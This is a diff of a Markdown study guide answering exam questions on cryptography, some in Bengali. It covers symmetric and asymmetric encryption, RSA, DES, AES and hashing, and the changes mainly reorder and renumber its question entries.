-   - Scales well: `n` users need only `n` key pairs, whereas symmetric encryption needs `n(n−1)/2` shared keys.
-
-   Disadvantages
-   - Far slower than symmetric encryption — roughly 100 to 1000 times slower.
-   - Requires a PKI with a trusted Certificate Authority to bind keys to identities.
-   - Larger key sizes: RSA needs 2048 bits for the security AES gets from 128.
-
-   Algorithms and uses
-   - RSA (based on the difficulty of factoring large primes), ECC (elliptic curves, same security with much smaller keys), Diffie-Hellman (key exchange only), DSA/ECDSA (signatures only).
-   - Used in HTTPS/TLS, SSH, PGP email, digital certificates, code signing and blockchain.
-   - In practice it is combined with symmetric encryption: RSA or ECDH exchanges an AES session key, then AES encrypts the actual data. This gets the security of asymmetric with the speed of symmetric.
-
-10. **Distinguish between Symmetric Encryption and Asymmetric Encryption. Give some examples of encryption algorithm. What are the different types of ciphers in cryptography? What are the factors to be considered for cryptographic strength?** *[Rupali Bank Ltd. Assistant Network Engineer 04.11.2023 compact it 533 (ET: MIST)]*
+8. **Distinguish between Symmetric Encryption and Asymmetric Encryption. Give some examples of encryption algorithm. What are the different types of ciphers in cryptography? What are the factors to be considered for cryptographic strength?** *[Rupali Bank Ltd. Assistant Network Engineer 04.11.2023 compact it 533 (ET: MIST)]*
 
 Answer:
 
@@ -1613,72 +1580,31 @@ Answer:
 
    ***Symmetric** — one key encrypts and decrypts. Fast, suitable for bulk data, but the key must somehow be delivered securely, and *n* users need *n(n−1)/2* keys. Examples: **AES, DES, 3DES, Blowfish, RC4**. **Asymmetric** — a public key encrypts and only the matching private key decrypts. Solves key distribution and enables digital signatures, but is far slower. Examples: **RSA, Diffie–Hellman, ECC, DSA**. Real systems use both: asymmetric to agree a session key, symmetric to carry the data. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
 
-11. **What is Symmetric and Asymmetric Encryption? Explain with example.** *[NPCBL Executive Trainee (Software) 26.05.2023 compact it 499 (ET: IBA)]*
+9. **Difference between symmetric and asymetric key encryption.** *[BEPZA Programmer 03.11.2023 compact it 562 (ET: N/A)]*
 
 Answer:
 
-    Symmetric encryption
-    - Uses ONE shared secret key for both encryption and decryption. Both parties must already have the same key.
-    - Fast and efficient, so it is used for bulk data.
-    - Examples: AES, DES, 3DES, Blowfish.
-
-    Example
-    - Alice and Bob agree on the secret key `K = 7` in advance.
-    - Alice encrypts `HELLO` by shifting each letter 7 places → `OLSSV`, and sends it.
-    - Bob decrypts by shifting back 7 → `HELLO`.
-    - Problem: how did they agree on `K = 7` safely in the first place? This is the key distribution problem.
-
-    Asymmetric encryption
-    - Uses a PAIR of mathematically linked keys — a public key that is published, and a private key kept secret.
-    - What one key encrypts, only the other can decrypt.
-    - Slow, so it is used for small data and key exchange.
-    - Examples: RSA, ECC, Diffie-Hellman.
-
-    Example
-    - Bob publishes his public key openly. He keeps his private key secret.
-    - Alice encrypts her message with Bob's public key and sends it.
-    - Only Bob's private key can decrypt it — not even Alice can decrypt it once sent.
-    - No secret had to be shared beforehand, which solves the key distribution problem.
-
-    How they work together in practice — HTTPS
-    - The browser and server use asymmetric encryption (RSA or ECDH) to agree on a random session key.
-    - Then all page data is encrypted with symmetric AES using that session key.
-    - This gives the key-distribution advantage of asymmetric encryption with the speed of symmetric encryption.
-
-   One key or two
-   ![Symmetric encryption with a single shared key, contrasted with asymmetric encryption using a public and private key pair](images/symmetric-vs-asymmetric-gfg.webp)
-
-   *Symmetric, by analogy, is one key that both locks and unlocks the door — everyone who needs in must be given a copy, and that copy can be stolen in transit. Asymmetric is an open padlock anyone may use to lock a box, while only the owner holds the key that opens it. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
-
-12. **What is symmetric and Asymmetric key explain with example?** *[Mongla Port Authority Assistant Programmer 2023 compact it 573 (ET: N/A)]*
-
-Answer:
-
-    Symmetric key
-    - A single secret key shared by both parties, used for both encryption and decryption.
-    - Analogy: a door lock where both people have identical copies of the same key.
-    - Example: a ZIP file protected with the password `bank123`. Anyone with that same password can open it. AES and DES work this way.
-
-    Asymmetric key
-    - A pair of keys — a public key distributed openly, and a private key kept secret by the owner.
-    - Analogy: a letterbox. Anyone can drop a letter in through the public slot, but only the owner's key opens it to take letters out.
-    - Example: Bob publishes his public key on his website. Anyone can encrypt a message to him with it, but only Bob's private key can decrypt it. RSA and ECC work this way.
-
-    | Point | Symmetric key | Asymmetric key |
+    | Point | Symmetric key encryption | Asymmetric key encryption |
     |---|---|---|
-    | Number of keys | One, shared | Two, a linked pair |
-    | Speed | Fast | Slow |
-    | Key sharing | Must be shared secretly | Public key is shared openly |
-    | Keys for 100 users | 4,950 | 200 |
-    | Digital signatures | Not possible | Possible |
-    | Algorithms | AES, DES, 3DES, Blowfish | RSA, ECC, Diffie-Hellman |
+    | Number of keys | One shared secret key | Two — a public and a private key |
+    | Key for encryption | The shared key | Receiver's public key |
+    | Key for decryption | The same shared key | Receiver's private key |
+    | Speed | Very fast | Much slower |
+    | Key distribution | The hard problem — the key must reach the other party securely | Solved — the public key is published openly |
+    | Keys needed for n users | `n(n−1)/2` | `2n` |
+    | Typical key size | 128-256 bits | 2048-4096 bits (RSA) |
+    | Digital signature | Not supported | Supported |
+    | Suitable for | Encrypting large volumes of data | Key exchange, signatures, small messages |
+    | Algorithms | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA |
 
-   Key pairs explained
-   ![A single shared key in symmetric encryption against the public/private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
+    - Practical reality: neither is used alone. Real systems such as TLS, PGP and SSH use hybrid encryption — asymmetric to establish a shared session key, then symmetric to encrypt the traffic.
 
-   *Worth remembering which way round the keys go: to send a **secret**, encrypt with the recipient's **public** key — only their private key opens it. To prove **who sent it**, encrypt (sign) with your own **private** key — anyone can verify with your public key. Secrecy and signing use the pair in opposite directions. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
+   The comparison
+   ![Symmetric key encryption and asymmetric key encryption shown side by side with their key usage](images/symmetric-vs-asymmetric-gfg.webp)
 
-13. **What is Cryptography? Difference between Symmetric and Asymmetric encryption with example. Draw and design public key encryption using Hash function. Draw a diagram for e-commerce online transactions.** *[Combined Bank Senior Officer (IT) 13.10.2023 compact it 512 (ET: MIST)]*
+   *Compare on five axes: **number of keys**, **speed**, **key distribution problem**, **scalability with many users**, and **typical use** (bulk data vs key exchange and signatures). (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
+
+10. **What is Cryptography? Difference between Symmetric and Asymmetric encryption with example. Draw and design public key encryption using Hash function. Draw a diagram for e-commerce online transactions.** *[Combined Bank Senior Officer (IT) 13.10.2023 compact it 512 (ET: MIST)]*
 
 Answer:
 
@@ -1727,7 +1653,72 @@ Answer:
     - Steps 1-8 are authorisation and complete in seconds. Step 9, settlement, is the actual movement of funds and happens later in a batch.
     - Security at each stage: TLS encrypts the channel, the card number is tokenised so the merchant never stores it, an OTP or 3-D Secure provides second-factor authentication, and the whole chain must be PCI DSS compliant.
 
-14. **The high level method of DES...** *[BPDB Assistant Engineer (CSE) 24.02.2023 compact it 450 (ET: BUET)]*
+11. **Breifly Explain Asymmetric encryption.** *[WZPGCL Assistant Engineer (CSE) 27.05.2023 compact it 501 (ET: N/A)]*
+
+Answer: Asymmetric encryption, also called public key cryptography, uses a MATHEMATICALLY LINKED PAIR of keys — a public key that anyone may hold, and a private key kept secret by the owner.
+
+   The rule
+   - Whatever one key encrypts, only the OTHER key can decrypt.
+   - Encrypt with the receiver's public key → only the receiver's private key can open it. This gives confidentiality.
+   - Encrypt (sign) with the sender's private key → anyone can verify it with the sender's public key. This gives authentication.
+
+   ![Asymmetric encryption: the sender encrypts the plaintext with the receiver's public key, and only the receiver's matching private key can turn the ciphertext back into plaintext](images/public-key-encryption-gfg.jpg)
+
+   *The two keys are a mathematically linked pair. The public key may be published to the whole world; only the private key, which never leaves its owner, can undo what the public key did. (Diagram: GeeksforGeeks, "Public Key Encryption".)*
+
+   Advantages
+   - Solves the key distribution problem — no secret needs to be shared in advance.
+   - Enables digital signatures and non-repudiation.
+   - Scales well: `n` users need only `n` key pairs, whereas symmetric encryption needs `n(n−1)/2` shared keys.
+
+   Disadvantages
+   - Far slower than symmetric encryption — roughly 100 to 1000 times slower.
+   - Requires a PKI with a trusted Certificate Authority to bind keys to identities.
+   - Larger key sizes: RSA needs 2048 bits for the security AES gets from 128.
+
+   Algorithms and uses
+   - RSA (based on the difficulty of factoring large primes), ECC (elliptic curves, same security with much smaller keys), Diffie-Hellman (key exchange only), DSA/ECDSA (signatures only).
+   - Used in HTTPS/TLS, SSH, PGP email, digital certificates, code signing and blockchain.
+   - In practice it is combined with symmetric encryption: RSA or ECDH exchanges an AES session key, then AES encrypts the actual data. This gets the security of asymmetric with the speed of symmetric.
+
+12. **What is Symmetric and Asymmetric Encryption? Explain with example.** *[NPCBL Executive Trainee (Software) 26.05.2023 compact it 499 (ET: IBA)]*
+
+Answer:
+
+    Symmetric encryption
+    - Uses ONE shared secret key for both encryption and decryption. Both parties must already have the same key.
+    - Fast and efficient, so it is used for bulk data.
+    - Examples: AES, DES, 3DES, Blowfish.
+
+    Example
+    - Alice and Bob agree on the secret key `K = 7` in advance.
+    - Alice encrypts `HELLO` by shifting each letter 7 places → `OLSSV`, and sends it.
+    - Bob decrypts by shifting back 7 → `HELLO`.
+    - Problem: how did they agree on `K = 7` safely in the first place? This is the key distribution problem.
+
+    Asymmetric encryption
+    - Uses a PAIR of mathematically linked keys — a public key that is published, and a private key kept secret.
+    - What one key encrypts, only the other can decrypt.
+    - Slow, so it is used for small data and key exchange.
+    - Examples: RSA, ECC, Diffie-Hellman.
+
+    Example
+    - Bob publishes his public key openly. He keeps his private key secret.
+    - Alice encrypts her message with Bob's public key and sends it.
+    - Only Bob's private key can decrypt it — not even Alice can decrypt it once sent.
+    - No secret had to be shared beforehand, which solves the key distribution problem.
+
+    How they work together in practice — HTTPS
+    - The browser and server use asymmetric encryption (RSA or ECDH) to agree on a random session key.
+    - Then all page data is encrypted with symmetric AES using that session key.
+    - This gives the key-distribution advantage of asymmetric encryption with the speed of symmetric encryption.
+
+   One key or two
+   ![Symmetric encryption with a single shared key, contrasted with asymmetric encryption using a public and private key pair](images/symmetric-vs-asymmetric-gfg.webp)
+
+   *Symmetric, by analogy, is one key that both locks and unlocks the door — everyone who needs in must be given a copy, and that copy can be stolen in transit. Asymmetric is an open padlock anyone may use to lock a box, while only the owner holds the key that opens it. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
+
+13. **The high level method of DES...** *[BPDB Assistant Engineer (CSE) 24.02.2023 compact it 450 (ET: BUET)]*
 
 Answer: DES (Data Encryption Standard) is a symmetric block cipher adopted in 1977. It encrypts 64-bit blocks with a 56-bit effective key (64 bits including 8 parity bits) through 16 rounds of a Feistel network.
 
@@ -1754,32 +1745,7 @@ Answer: DES (Data Encryption Standard) is a symmetric block cipher adopted in 19
     - 3DES applied DES three times for a 112-bit effective key, but is slow and now also deprecated.
     - AES replaced it in 2001, with 128-bit blocks and 128/192/256-bit keys.
 
-15. **Difference between symmetric and asymetric key encryption.** *[BEPZA Programmer 03.11.2023 compact it 562 (ET: N/A)]*
-
-Answer:
-
-    | Point | Symmetric key encryption | Asymmetric key encryption |
-    |---|---|---|
-    | Number of keys | One shared secret key | Two — a public and a private key |
-    | Key for encryption | The shared key | Receiver's public key |
-    | Key for decryption | The same shared key | Receiver's private key |
-    | Speed | Very fast | Much slower |
-    | Key distribution | The hard problem — the key must reach the other party securely | Solved — the public key is published openly |
-    | Keys needed for n users | `n(n−1)/2` | `2n` |
-    | Typical key size | 128-256 bits | 2048-4096 bits (RSA) |
-    | Digital signature | Not supported | Supported |
-    | Suitable for | Encrypting large volumes of data | Key exchange, signatures, small messages |
-    | Algorithms | AES, DES, 3DES, Blowfish, RC4 | RSA, ECC, Diffie-Hellman, DSA |
-
-    - Practical reality: neither is used alone. Real systems such as TLS, PGP and SSH use hybrid encryption — asymmetric to establish a shared session key, then symmetric to encrypt the traffic.
-
-   The comparison
-   ![Symmetric key encryption and asymmetric key encryption shown side by side with their key usage](images/symmetric-vs-asymmetric-gfg.webp)
-
-   *Compare on five axes: **number of keys**, **speed**, **key distribution problem**, **scalability with many users**, and **typical use** (bulk data vs key exchange and signatures). (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
-
-16. **Identify the type of algorithm? (i) MD5 (ii) AES (iii) RSA (iv) Diffie-Hellman** *[BAPEX Assistant General Manager (ICT) 20.01.2023 compact it 461 (ET: BUET)]*
-
+14. **Identify the type of algorithm? (i) MD5 (ii) AES (iii) RSA (iv) Diffie-Hellman** *[BAPEX Assistant General Manager (ICT) 20.01.2023 compact it 461 (ET: BUET)]*
 
     Answer:
 
@@ -1807,7 +1773,35 @@ Answer:
     Points to note
     - Real systems use all three together. TLS: **Diffie-Hellman** agrees a session key, **RSA or ECDSA** authenticates the server through its certificate, **AES** encrypts the data, and **SHA-256** protects integrity.
 
-17. **Describe RSA Algorithm and how it works?** *[Teletalk Assistant Manager (IT) 2023 compact it 467 (ET: N/A)]*
+15. **What is symmetric and Asymmetric key explain with example?** *[Mongla Port Authority Assistant Programmer 2023 compact it 573 (ET: N/A)]*
+
+Answer:
+
+    Symmetric key
+    - A single secret key shared by both parties, used for both encryption and decryption.
+    - Analogy: a door lock where both people have identical copies of the same key.
+    - Example: a ZIP file protected with the password `bank123`. Anyone with that same password can open it. AES and DES work this way.
+
+    Asymmetric key
+    - A pair of keys — a public key distributed openly, and a private key kept secret by the owner.
+    - Analogy: a letterbox. Anyone can drop a letter in through the public slot, but only the owner's key opens it to take letters out.
+    - Example: Bob publishes his public key on his website. Anyone can encrypt a message to him with it, but only Bob's private key can decrypt it. RSA and ECC work this way.
+
+    | Point | Symmetric key | Asymmetric key |
+    |---|---|---|
+    | Number of keys | One, shared | Two, a linked pair |
+    | Speed | Fast | Slow |
+    | Key sharing | Must be shared secretly | Public key is shared openly |
+    | Keys for 100 users | 4,950 | 200 |
+    | Digital signatures | Not possible | Possible |
+    | Algorithms | AES, DES, 3DES, Blowfish | RSA, ECC, Diffie-Hellman |
+
+   Key pairs explained
+   ![A single shared key in symmetric encryption against the public/private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
+
+   *Worth remembering which way round the keys go: to send a **secret**, encrypt with the recipient's **public** key — only their private key opens it. To prove **who sent it**, encrypt (sign) with your own **private** key — anyone can verify with your public key. Secrecy and signing use the pair in opposite directions. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
+
+16. **Describe RSA Algorithm and how it works?** *[Teletalk Assistant Manager (IT) 2023 compact it 467 (ET: N/A)]*
 
 Answer: RSA is an asymmetric encryption algorithm developed by Rivest, Shamir and Adleman in 1977. Its security rests on the fact that multiplying two large primes is easy, but factoring the product back into those primes is computationally infeasible.
 
@@ -1844,7 +1838,7 @@ Answer: RSA is an asymmetric encryption algorithm developed by Rivest, Shamir an
 
    *RSA rests on one fact: multiplying two large primes is easy, splitting the product back is not. Pick primes `p` and `q`; `n = p×q`; `φ(n) = (p−1)(q−1)`; choose `e` coprime with `φ(n)`; compute `d` such that `e·d ≡ 1 (mod φ(n))`. Public key `(e, n)`, private key `(d, n)`. Encrypt `C = Mᵉ mod n`, decrypt `M = C^d mod n`. (Diagram: GeeksforGeeks, "RSA Algorithm in Cryptography".)*
 
-18. **অথবা, (ক) Private key এবং Public key উদাহরণসহ ব্যাখ্যা করুন।** *[17th NTRCA Lecturer (ICT) (CSE): 2023 compact it 614 (ET: N/A)]*
+17. **অথবা, (ক) Private key এবং Public key উদাহরণসহ ব্যাখ্যা করুন।** *[17th NTRCA Lecturer (ICT) (CSE): 2023 compact it 614 (ET: N/A)]*
 
 Answer: In asymmetric cryptography every user has a mathematically linked PAIR of keys.
 
@@ -1881,7 +1875,7 @@ Answer: In asymmetric cryptography every user has a mathematically linked PAIR o
 
    *উদাহরণ — করিম রহিমকে গোপন বার্তা পাঠাতে চান। করিম রহিমের **public key** (যা সবাই জানে) দিয়ে বার্তাটি এনক্রিপ্ট করেন। পথে কেউ ধরলেও খুলতে পারবে না, কারণ খোলার একমাত্র উপায় রহিমের **private key**, যা কেবল রহিমের কাছেই আছে। (Diagram: GeeksforGeeks, "Public Key Encryption".)*
 
-19. **(খ) Plaintext ও Cipher text এর পার্থক্য লিখুন।** *[17th NTRCA Lecturer (ICT) (CSE): 2023 compact it 614 (ET: N/A)]*
+18. **(খ) Plaintext ও Cipher text এর পার্থক্য লিখুন।** *[17th NTRCA Lecturer (ICT) (CSE): 2023 compact it 614 (ET: N/A)]*
 
 Answer:
 
@@ -1902,6 +1896,35 @@ Answer:
     ```
 
     - The whole purpose of cryptography is to keep data as ciphertext whenever it is exposed — travelling over a network or stored on a disk — and convert it to plaintext only inside the trusted endpoint that is authorised to read it.
+
+19. **Explain the operational difference between Hashing and Encryption. [SO IT 25-07-2026]** *[DESCO Assistant Engineer (CSE) 10.09.2022 compact it 701 (ET: BUET)], [BKSP Assistant Programmer 03.12.2022 compact it 730 (ET: N/A)]*
+
+Answer: The core difference is reversibility. Encryption is a TWO-WAY process designed to be undone; hashing is a ONE-WAY process designed never to be undone.
+
+   | Point | Encryption | Hashing |
+   |---|---|---|
+   | Direction | Two-way — reversible with the key | One-way — cannot be reversed |
+   | Key required | Yes, for both encryption and decryption | No key |
+   | Output length | Same size as input or larger | Fixed length, regardless of input size |
+   | Purpose | Confidentiality — keep data secret | Integrity — prove data has not changed |
+   | Recovering the original | Possible with the correct key | Impossible; can only compare hashes |
+   | Same input twice | May give different output (with a random IV) | Always gives the identical output |
+   | Algorithms | AES, DES, 3DES, RSA, Blowfish | MD5, SHA-1, SHA-256, SHA-512, bcrypt |
+   | Typical use | Encrypting a message, file or database column | Password storage, file integrity check, digital signature |
+
+   Operational example
+   - Encryption: `"Hello"` + key → `"X8#kL2p"` → decrypt with the key → `"Hello"` again.
+   - Hashing: `"Hello"` → `185f8db32271fe25...` (64 hex characters for SHA-256). There is no way to get `"Hello"` back from that value.
+
+   Why passwords are HASHED, not encrypted
+   - If a password database is stolen, encrypted passwords can be decrypted once the key is found. Hashed passwords cannot be reversed at all.
+   - Login works by hashing the entered password and comparing the two hashes — the system never needs to know the actual password.
+   - A salt (a random value added before hashing) is used so that two users with the same password get different hashes, defeating rainbow tables.
+
+   Hashing is not encryption
+   ![A hash function taking an input of any length and producing a fixed-length digest, with no way to run the process backwards](images/hash-function-gfg.webp)
+
+   ***Encryption is two-way** — it exists so that the data can be recovered, with a key. **Hashing is one-way** — it produces a fixed-length digest and is designed so that the input cannot be recovered at all. That is why passwords are hashed (nobody, including the bank, needs to read them back) and why messages are encrypted (the recipient must read them). A hash also detects tampering: change one bit of input and the whole digest changes. (Diagram: GeeksforGeeks, "Hash Functions".)*
 
 20. **What is SHA-256 and SHA-512 in network security, what is avalanche effect, is it desirable or undesirable.** *[RPGCL Assistant Manager (ICT) 2022 compact it 655 (ET: BUET)]*
 
@@ -1940,7 +1963,84 @@ Answer:
 
    ***SHA-256** and **SHA-512** are members of the SHA-2 family, producing 256-bit and 512-bit digests respectively; both are one-way and collision-resistant, and SHA-256 underpins TLS certificates and Bitcoin. The **avalanche effect** means that changing a single input bit flips roughly half the output bits — and it is **highly desirable**, because without it similar inputs would give similar digests and an attacker could work backwards towards the original. (Diagram: GeeksforGeeks, "Hash Functions".)*
 
-21. **(ii) Symmetric Key Encryption and Asymmetric Key Encryption ব্যাখ্যা করুন।** *[BPSC Assistant Programmer (Ministry of Commerce) 2021 compact it 790 (ET: N/A)]*
+21. **(b) Describe secret key and public key encryption.** *[BPSC (Security Services Division) Assistant Maintenance Engineer 15.12.2021 compact it 896 (ET: N/A)]*
+
+Answer:
+
+    Secret key encryption (symmetric)
+    - One shared secret key is used for both encryption and decryption, so both parties must hold the same key.
+    - Process: `C = E(P, K)` to encrypt, `P = D(C, K)` to decrypt, with the same `K`.
+    - Strengths: very fast, low computational load, suitable for encrypting large files and network streams.
+    - Weaknesses: the key must be delivered to the other party over a secure channel, which is the classic key distribution problem. Key count grows as `n(n−1)/2`.
+    - Algorithms: AES, DES, 3DES, Blowfish.
+
+    Public key encryption (asymmetric)
+    - A mathematically linked key pair. The public key is published; the private key is kept secret.
+    - Process: encrypt with the receiver's public key, decrypt with the receiver's private key.
+    - Strengths: no prior secret sharing, supports digital signatures and non-repudiation, key count is only `2n`.
+    - Weaknesses: much slower, requires larger keys, needs a PKI and trusted Certificate Authority.
+    - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
+
+    Combined use
+    ```
+    HYBRID CRYPTOGRAPHY - how TLS, PGP and almost every real system works
+
+      ASYMMETRIC (slow, but solves key distribution)
+         used ONCE, to exchange a random session key
+                        |
+                        v
+      SYMMETRIC (fast, but needs a shared key)
+         used for ALL the actual data, with that session key
+
+    Why both: asymmetric is roughly 1000x slower than symmetric, so it would
+    be far too slow for bulk data. Symmetric alone cannot solve the problem of
+    getting the key to the other side safely. Each covers the other's weakness.
+    ```
+    - This hybrid model is used by TLS, SSH, PGP and virtually every secure protocol, because it gets the security properties of public key cryptography at the speed of secret key cryptography.
+
+   Secret key and public key
+   ![A shared secret key in symmetric encryption beside the public and private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
+
+   ***Secret-key (symmetric)** encryption shares one key between the two parties; its whole security rests on keeping that key secret and getting it there safely. **Public-key (asymmetric)** encryption publishes one half of the pair, so no secret ever has to travel — which is what makes secure communication between strangers possible at all. (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
+
+22. **Write two symmetric key algorithm name.** *[JGTDSL Assistant Engineer (CSE) 08.10.2021 compact it 859 (ET: N/A)]*
+
+    Answer: Two symmetric key algorithms:
+
+    1. AES — Advanced Encryption Standard
+    - The **current global standard**, adopted by NIST in **2001** after an open international competition (the winning design was called Rijndael).
+    - A **block cipher**: it encrypts **128-bit** blocks at a time.
+    - Key sizes: **128, 192 or 256 bits**, giving 10, 12 or 14 rounds.
+    - Each round applies four steps — SubBytes, ShiftRows, MixColumns and AddRoundKey.
+    - Very fast, especially because modern CPUs have **AES-NI** hardware instructions for it.
+    - Used by HTTPS/TLS, VPNs, Wi-Fi WPA2/WPA3, BitLocker and FileVault.
+    - No practical attack is known against full AES.
+
+    2. DES — Data Encryption Standard
+    - The **older US standard**, adopted in **1977**, designed by IBM.
+    - A **Feistel block cipher**: 64-bit blocks, 16 rounds, and a 64-bit key of which only **56 bits** are effective (8 bits are parity).
+    - Now **broken**: 2^56 keys is small enough to brute-force, which was publicly demonstrated in 1998 in a few days.
+    - Replaced first by **3DES** (DES applied three times, 112-bit effective key — now also deprecated) and then by AES.
+
+    Other symmetric algorithms worth naming
+
+| Algorithm | Type | Note |
+|---|---|---|
+| 3DES | block | DES three times; deprecated, slow |
+| Blowfish / Twofish | block | free, designed by Bruce Schneier |
+| RC4 | stream | broken, removed from TLS |
+| ChaCha20 | stream | modern, fast in software, used in TLS beside AES |
+| IDEA | block | used in early PGP |
+
+    What "symmetric" means, and its one weakness
+    - **The same key encrypts and decrypts**, so both parties must already share that key.
+    - Strength: very fast, ideal for bulk data.
+    - Weakness: **key distribution**. Getting the shared key to the other side safely is the whole problem — and it is the problem asymmetric cryptography was invented to solve. Real systems therefore use **both**: asymmetric to deliver the session key, symmetric to encrypt the data.
+
+    Points to note
+    - If only two names are wanted, **AES and DES** are the safest answer. Add one line each — "AES, the current 128/192/256-bit standard" and "DES, the obsolete 56-bit one" — to show you know why one replaced the other.
+
+23. **(ii) Symmetric Key Encryption and Asymmetric Key Encryption ব্যাখ্যা করুন।** *[BPSC Assistant Programmer (Ministry of Commerce) 2021 compact it 790 (ET: N/A)]*
 
 Answer:
 
@@ -1968,8 +2068,7 @@ Answer:
 
    ***Symmetric key** — একই চাবিতে এনক্রিপ্ট ও ডিক্রিপ্ট; দ্রুত, কিন্তু চাবি নিরাপদে পৌঁছে দেওয়াই প্রধান সমস্যা (AES, DES)। **Asymmetric key** — public key দিয়ে এনক্রিপ্ট, private key দিয়ে ডিক্রিপ্ট; চাবি বিতরণের সমস্যা মেটে এবং ডিজিটাল স্বাক্ষর সম্ভব হয়, তবে ধীর (RSA, ECC)। (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
 
-22. **(a) What is meant by Encryption and Decryption?** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 796 (ET: N/A)]*
-
+24. **(a) What is meant by Encryption and Decryption?** *[BPSC Sub-Assistant Engineer (Ministry of Agriculture) 2021 compact it 796 (ET: N/A)]*
 
     Answer:
 
@@ -2016,7 +2115,7 @@ Answer:
     - Encryption is **two-way** (reversible with the key); hashing is **one-way** (no key, no way back). Do not mix them.
     - **Encoding** (Base64) is neither — it has no key and protects nothing. It only changes the representation.
 
-23. **Difference between private key and public key.** *[BCC CA Monitoring System Project 2021 compact it 829 (ET: N/A)]*
+25. **Difference between private key and public key.** *[BCC CA Monitoring System Project 2021 compact it 829 (ET: N/A)]*
 
 Answer:
 
@@ -2041,84 +2140,6 @@ Answer:
    ![The public and private key pair of asymmetric encryption contrasted with a single symmetric key](images/symmetric-vs-asymmetric-gfg.webp)
 
    ***Public key** সবার জন্য উন্মুক্ত — এটি দিয়ে বার্তা এনক্রিপ্ট করা হয় বা স্বাক্ষর যাচাই করা হয়। **Private key** কেবল মালিকের কাছে থাকে — এটি দিয়ে বার্তা ডিক্রিপ্ট করা হয় বা স্বাক্ষর তৈরি করা হয়। দুটি গাণিতিকভাবে জোড়া, কিন্তু একটি থেকে অন্যটি বের করা বাস্তবে অসম্ভব। (Diagram: GeeksforGeeks, "Symmetric and Asymmetric Key Encryption".)*
-
-24. **Write two symmetric key algorithm name.** *[JGTDSL Assistant Engineer (CSE) 08.10.2021 compact it 859 (ET: N/A)]*
-
-
-    Answer: Two symmetric key algorithms:
-
-    1. AES — Advanced Encryption Standard
-    - The **current global standard**, adopted by NIST in **2001** after an open international competition (the winning design was called Rijndael).
-    - A **block cipher**: it encrypts **128-bit** blocks at a time.
-    - Key sizes: **128, 192 or 256 bits**, giving 10, 12 or 14 rounds.
-    - Each round applies four steps — SubBytes, ShiftRows, MixColumns and AddRoundKey.
-    - Very fast, especially because modern CPUs have **AES-NI** hardware instructions for it.
-    - Used by HTTPS/TLS, VPNs, Wi-Fi WPA2/WPA3, BitLocker and FileVault.
-    - No practical attack is known against full AES.
-
-    2. DES — Data Encryption Standard
-    - The **older US standard**, adopted in **1977**, designed by IBM.
-    - A **Feistel block cipher**: 64-bit blocks, 16 rounds, and a 64-bit key of which only **56 bits** are effective (8 bits are parity).
-    - Now **broken**: 2^56 keys is small enough to brute-force, which was publicly demonstrated in 1998 in a few days.
-    - Replaced first by **3DES** (DES applied three times, 112-bit effective key — now also deprecated) and then by AES.
-
-    Other symmetric algorithms worth naming
-
-| Algorithm | Type | Note |
-|---|---|---|
-| 3DES | block | DES three times; deprecated, slow |
-| Blowfish / Twofish | block | free, designed by Bruce Schneier |
-| RC4 | stream | broken, removed from TLS |
-| ChaCha20 | stream | modern, fast in software, used in TLS beside AES |
-| IDEA | block | used in early PGP |
-
-    What "symmetric" means, and its one weakness
-    - **The same key encrypts and decrypts**, so both parties must already share that key.
-    - Strength: very fast, ideal for bulk data.
-    - Weakness: **key distribution**. Getting the shared key to the other side safely is the whole problem — and it is the problem asymmetric cryptography was invented to solve. Real systems therefore use **both**: asymmetric to deliver the session key, symmetric to encrypt the data.
-
-    Points to note
-    - If only two names are wanted, **AES and DES** are the safest answer. Add one line each — "AES, the current 128/192/256-bit standard" and "DES, the obsolete 56-bit one" — to show you know why one replaced the other.
-
-25. **(b) Describe secret key and public key encryption.** *[BPSC (Security Services Division) Assistant Maintenance Engineer 15.12.2021 compact it 896 (ET: N/A)]*
-
-Answer:
-
-    Secret key encryption (symmetric)
-    - One shared secret key is used for both encryption and decryption, so both parties must hold the same key.
-    - Process: `C = E(P, K)` to encrypt, `P = D(C, K)` to decrypt, with the same `K`.
-    - Strengths: very fast, low computational load, suitable for encrypting large files and network streams.
-    - Weaknesses: the key must be delivered to the other party over a secure channel, which is the classic key distribution problem. Key count grows as `n(n−1)/2`.
-    - Algorithms: AES, DES, 3DES, Blowfish.
-
-    Public key encryption (asymmetric)
-    - A mathematically linked key pair. The public key is published; the private key is kept secret.
-    - Process: encrypt with the receiver's public key, decrypt with the receiver's private key.
-    - Strengths: no prior secret sharing, supports digital signatures and non-repudiation, key count is only `2n`.
-    - Weaknesses: much slower, requires larger keys, needs a PKI and trusted Certificate Authority.
-    - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
-
-    Combined use
-    ```
-    HYBRID CRYPTOGRAPHY - how TLS, PGP and almost every real system works
-
-      ASYMMETRIC (slow, but solves key distribution)
-         used ONCE, to exchange a random session key
-                        |
-                        v
-      SYMMETRIC (fast, but needs a shared key)
-         used for ALL the actual data, with that session key
-
-    Why both: asymmetric is roughly 1000x slower than symmetric, so it would
-    be far too slow for bulk data. Symmetric alone cannot solve the problem of
-    getting the key to the other side safely. Each covers the other's weakness.
-    ```
-    - This hybrid model is used by TLS, SSH, PGP and virtually every secure protocol, because it gets the security properties of public key cryptography at the speed of secret key cryptography.
-
-   Secret key and public key
-   ![A shared secret key in symmetric encryption beside the public and private key pair of asymmetric encryption](images/symmetric-vs-asymmetric-gfg.webp)
-
